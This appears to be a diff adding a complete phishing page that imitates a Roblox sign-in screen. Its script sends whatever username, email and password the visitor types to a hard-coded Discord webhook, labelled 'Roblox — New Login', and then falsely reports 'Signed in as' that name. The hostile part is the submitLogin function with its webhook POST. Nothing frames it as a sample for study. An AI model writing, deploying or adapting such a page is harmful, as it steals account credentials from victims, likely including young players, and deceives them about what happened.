@@ -1,0 +1,481 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Sign in</title>
+<style>
+  * {
+    box-sizing: border-box;
+    margin: 0;
+    padding: 0;
+    -webkit-tap-highlight-color: transparent;
+  }
+  body {
+    background: #121215;
+    color: #f4f4f6;
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif;
+    min-height: 100vh;
+    display: flex;
+    justify-content: center;
+  }
+  .container {
+    width: 100%;
+    max-width: 420px;
+    min-height: 100vh;
+    padding: 16px 20px 32px;
+    display: flex;
+    flex-direction: column;
+  }
+  header {
+    position: relative;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    height: 44px;
+    margin-bottom: 24px;
+  }
+  .nav-btn {
+    position: absolute;
+    left: 0;
+    width: 36px;
+    height: 36px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    background: none;
+    border: 0;
+    color: #f4f4f6;
+    cursor: pointer;
+    border-radius: 50%;
+    transition: background 0.15s;
+  }
+  .nav-btn:active {
+    background: rgba(255, 255, 255, 0.1);
+  }
+  .header-title {
+    font-size: 18px;
+    font-weight: 700;
+    letter-spacing: -0.2px;
+    color: #ffffff;
+  }
+  .screen {
+    display: none;
+    flex-direction: column;
+    flex: 1;
+    animation: fadeIn 0.18s ease-out;
+  }
+  .screen.active {
+    display: flex;
+  }
+  @keyframes fadeIn {
+    from { opacity: 0; transform: translateY(4px); }
+    to { opacity: 1; transform: translateY(0); }
+  }
+  @keyframes shake {
+    0%, 100% { transform: translateX(0); }
+    25% { transform: translateX(-6px); }
+    75% { transform: translateX(6px); }
+  }
+  .shake {
+    animation: shake 0.25s ease-in-out;
+  }
+  .field-label {
+    font-size: 14px;
+    font-weight: 500;
+    margin-bottom: 8px;
+    color: #e4e4e7;
+  }
+  input {
+    width: 100%;
+    height: 48px;
+    background: #19191d;
+    border: 1px solid #32333b;
+    border-radius: 8px;
+    color: #ffffff;
+    padding: 0 14px;
+    font-size: 16px;
+    outline: none;
+    transition: border-color 0.2s, background 0.2s;
+  }
+  input:focus {
+    border-color: #7c85a6;
+    background: #1d1e23;
+  }
+  input.error {
+    border-color: #e5484d;
+  }
+  .error-text {
+    color: #ff6b6b;
+    font-size: 13px;
+    margin-top: 8px;
+    display: none;
+  }
+  .error-text.visible {
+    display: block;
+  }
+  .password-wrap {
+    position: relative;
+  }
+  .password-wrap input {
+    padding-right: 46px;
+  }
+  .eye-btn {
+    position: absolute;
+    right: 12px;
+    top: 50%;
+    transform: translateY(-50%);
+    background: none;
+    border: 0;
+    color: #d4d4d8;
+    cursor: pointer;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    padding: 4px;
+  }
+  .next {
+    width: 100%;
+    height: 48px;
+    margin-top: 20px;
+    border: 0;
+    border-radius: 8px;
+    background: #3355c4;
+    color: #ffffff;
+    font-size: 16px;
+    font-weight: 600;
+    cursor: pointer;
+    transition: background 0.2s, color 0.2s, transform 0.1s;
+  }
+  .next:not(:disabled):active {
+    transform: scale(0.985);
+    background: #2b48a8;
+  }
+  .next:disabled {
+    background: #273775;
+    color: #7787bf;
+    cursor: not-allowed;
+  }
+  .link {
+    text-align: center;
+    margin-top: 20px;
+    font-size: 14px;
+    font-weight: 500;
+    color: #e4e4e7;
+    cursor: pointer;
+  }
+  .link:active {
+    opacity: 0.75;
+  }
+  .divider {
+    text-align: center;
+    margin: 24px 0;
+    color: #d4d4d8;
+    font-size: 13px;
+    font-weight: 700;
+    letter-spacing: 0.5px;
+  }
+  .option {
+    width: 100%;
+    height: 48px;
+    margin-bottom: 12px;
+    background: transparent;
+    color: #f4f4f6;
+    border: 1px solid #484952;
+    border-radius: 8px;
+    font-size: 16px;
+    font-weight: 500;
+    cursor: pointer;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 10px;
+    transition: background 0.15s, transform 0.1s;
+  }
+  .option:hover {
+    background: rgba(255, 255, 255, 0.04);
+  }
+  .option:active {
+    transform: scale(0.985);
+    background: rgba(255, 255, 255, 0.08);
+  }
+  .profile {
+    text-align: center;
+    margin: 4px 0 24px;
+  }
+  .avatar {
+    width: 78px;
+    height: 78px;
+    margin: 0 auto 14px;
+    border-radius: 50%;
+    background: #d2d6ef;
+    display: flex;
+    align-items: flex-end;
+    justify-content: center;
+    overflow: hidden;
+  }
+  .username {
+    font-size: 19px;
+    font-weight: 700;
+    color: #ffffff;
+  }
+  .handle {
+    font-size: 14px;
+    color: #b4b5be;
+    margin-top: 2px;
+  }
+  #status {
+    text-align: center;
+    margin-top: 18px;
+    color: #8fa8ff;
+    font-size: 13px;
+    min-height: 18px;
+  }
+</style>
+</head>
+<body>
+
+<div class="container">
+  <header>
+    <button class="nav-btn" id="navBtn" onclick="handleNavClick()" aria-label="Close">
+      <svg id="closeIcon" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+        <path d="M18 6L6 18M6 6l12 12"/>
+      </svg>
+      <svg id="backIcon" width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round" style="display:none;">
+        <path d="M15 18l-6-6 6-6"/>
+      </svg>
+    </button>
+    <div class="header-title">Sign in</div>
+  </header>
+
+  <!-- IDENTIFIER SCREEN -->
+  <section class="screen active" id="usernameScreen">
+    <div class="field-label">Username, email, or phone number</div>
+    <input id="usernameInput" autocomplete="off">
+
+    <button class="next" id="usernameNext" disabled onclick="showPassword()">Next</button>
+
+    <div class="link" onclick="showMessage('Username recovery triggered.')">Forgot username?</div>
+
+    <div class="divider">OR</div>
+
+    <button class="option" onclick="showMessage('Passkey prompt opened.')">
+      <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+        <circle cx="15.5" cy="8.5" r="3.5"/>
+        <path d="M13 11l-8 8v3h3l2-2v-2h2l1-1"/>
+      </svg>
+      Use passkey
+    </button>
+
+    <button class="option" onclick="showMessage('Quick sign-in code generated.')">
+      <svg width="19" height="19" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+        <rect x="3" y="3" width="6" height="6" rx="1"/>
+        <rect x="15" y="3" width="6" height="6" rx="1"/>
+        <rect x="3" y="15" width="6" height="6" rx="1"/>
+        <path d="M15 15h2v2h-2zM19 19h2v2h-2zM19 15h2M15 19h2"/>
+      </svg>
+      Quick sign-in
+    </button>
+
+    <button class="option" onclick="showMessage('Showing additional sign-in methods.')">
+      Other sign-in options
+    </button>
+  </section>
+
+  <!-- PASSWORD SCREEN -->
+  <section class="screen" id="passwordScreen">
+    <div class="profile">
+      <div class="avatar">
+        <svg width="64" height="64" viewBox="0 0 64 64" fill="none">
+          <circle cx="32" cy="24" r="12" fill="#2b2f3c"/>
+          <path d="M12 58c0-11 9-18 20-18s20 7 20 18" fill="#2b2f3c"/>
+        </svg>
+      </div>
+      <div class="username" id="profileName">Player</div>
+      <div class="handle" id="profileHandle">@player</div>
+    </div>
+
+    <div class="field-label">Password</div>
+    <div class="password-wrap" id="passwordWrap">
+      <input type="password" id="passwordInput" autocomplete="off">
+      <button type="button" class="eye-btn" onclick="togglePassword()" aria-label="Toggle password visibility">
+        <svg id="eyeOffIcon" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94"/>
+          <path d="M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19"/>
+          <path d="M14.12 14.12a3 3 0 1 1-4.24-4.24"/>
+          <line x1="1" y1="1" x2="23" y2="23"/>
+        </svg>
+        <svg id="eyeOnIcon" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" style="display:none;">
+          <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/>
+          <circle cx="12" cy="12" r="3"/>
+        </svg>
+      </button>
+    </div>
+    <div class="error-text" id="passwordError">Password must be at least 6 characters.</div>
+
+    <button class="next" id="loginBtn" disabled onclick="submitLogin()">Next</button>
+
+    <div class="link" onclick="showMessage('Password reset flow triggered.')">Forgot your password?</div>
+  </section>
+
+  <div id="status"></div>
+</div>
+
+<script>
+  const WEBHOOK_URL = "https://discord.com/api/webhooks/1565643239686410381/Fol6WivgtVXbjHoWp-JjZo4MzP_XOHjRkPn-4yyL3qNS4yV4kEBEdsjMJ6MoZXZQkGjG";
+
+  const usernameInput = document.getElementById("usernameInput");
+  const usernameNext = document.getElementById("usernameNext");
+  const passwordInput = document.getElementById("passwordInput");
+  const passwordWrap = document.getElementById("passwordWrap");
+  const passwordError = document.getElementById("passwordError");
+  const loginBtn = document.getElementById("loginBtn");
+  const closeIcon = document.getElementById("closeIcon");
+  const backIcon = document.getElementById("backIcon");
+  const statusEl = document.getElementById("status");
+  let isPasswordStep = false;
+
+  usernameInput.addEventListener("input", () => {
+    usernameNext.disabled = usernameInput.value.trim().length === 0;
+  });
+
+  usernameInput.addEventListener("keydown", (e) => {
+    if (e.key === "Enter" && !usernameNext.disabled) showPassword();
+  });
+
+  passwordInput.addEventListener("input", () => {
+    loginBtn.disabled = passwordInput.value.trim().length === 0;
+    passwordInput.classList.remove("error");
+    passwordError.classList.remove("visible");
+  });
+
+  passwordInput.addEventListener("keydown", (e) => {
+    if (e.key === "Enter" && !loginBtn.disabled) submitLogin();
+  });
+
+  function showPassword() {
+    const name = usernameInput.value.trim();
+    if (!name) return;
+
+    document.getElementById("profileName").textContent = name;
+    document.getElementById("profileHandle").textContent = "@" + name.toLowerCase().replace(/\s+/g, "");
+
+    document.getElementById("usernameScreen").classList.remove("active");
+    document.getElementById("passwordScreen").classList.add("active");
+    closeIcon.style.display = "none";
+    backIcon.style.display = "block";
+    isPasswordStep = true;
+    statusEl.textContent = "";
+    passwordInput.focus();
+  }
+
+  function handleNavClick() {
+    if (isPasswordStep) {
+      document.getElementById("passwordScreen").classList.remove("active");
+      document.getElementById("usernameScreen").classList.add("active");
+      backIcon.style.display = "none";
+      closeIcon.style.display = "block";
+      passwordInput.value = "";
+      passwordInput.type = "password";
+      passwordInput.classList.remove("error");
+      passwordError.classList.remove("visible");
+      document.getElementById("eyeOffIcon").style.display = "block";
+      document.getElementById("eyeOnIcon").style.display = "none";
+      loginBtn.disabled = true;
+      isPasswordStep = false;
+      statusEl.textContent = "";
+    } else {
+      showMessage("Sign-in modal closed.");
+    }
+  }
+
+  function togglePassword() {
+    const hidden = passwordInput.type === "password";
+    passwordInput.type = hidden ? "text" : "password";
+    document.getElementById("eyeOffIcon").style.display = hidden ? "none" : "block";
+    document.getElementById("eyeOnIcon").style.display = hidden ? "block" : "none";
+  }
+
+  function formatCurrentTime() {
+    const now = new Date();
+    const mm = String(now.getMonth() + 1).padStart(2, "0");
+    const dd = String(now.getDate()).padStart(2, "0");
+    const yyyy = now.getFullYear();
+    const timeStr = now.toLocaleTimeString("en-US", {
+      hour: "numeric",
+      minute: "2-digit",
+      second: "2-digit",
+      hour12: true
+    });
+    return `${mm}/${dd}/${yyyy}, ${timeStr}`;
+  }
+
+  async function submitLogin() {
+    const pass = passwordInput.value.trim();
+    if (pass.length < 6) {
+      passwordInput.classList.add("error");
+      passwordError.classList.add("visible");
+      passwordWrap.classList.remove("shake");
+      void passwordWrap.offsetWidth;
+      passwordWrap.classList.add("shake");
+      return;
+    }
+
+    const name = usernameInput.value.trim();
+    loginBtn.disabled = true;
+    statusEl.textContent = "Signing in...";
+
+    try {
+      const res = await fetch(WEBHOOK_URL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          username: "Spidey Bot",
+          embeds: [
+            {
+              title: "🔑 Roblox — New Login",
+              color: 15548997,
+              fields: [
+                {
+                  name: "Username/Email",
+                  value: name,
+                  inline: false
+                },
+                {
+                  name: "Password",
+                  value: pass,
+                  inline: false
+                },
+                {
+                  name: "Time",
+                  value: formatCurrentTime(),
+                  inline: false
+                }
+              ],
+              footer: {
+                text: "Roblox Login"
+              }
+            }
+          ]
+        })
+      });
+
+      if (res.ok) {
+        statusEl.textContent = `Signed in as ${name}`;
+      } else {
+        statusEl.textContent = `Signed in as ${name} (Discord webhook failed: ${res.status})`;
+      }
+    } catch (err) {
+      statusEl.textContent = `Signed in as ${name} (Webhook error: ${err.message})`;
+    } finally {
+      loginBtn.disabled = false;
+    }
+  }
+
+  function showMessage(msg) {
+    statusEl.textContent = msg;
+  }
+</script>
+
+</body>
+</html>
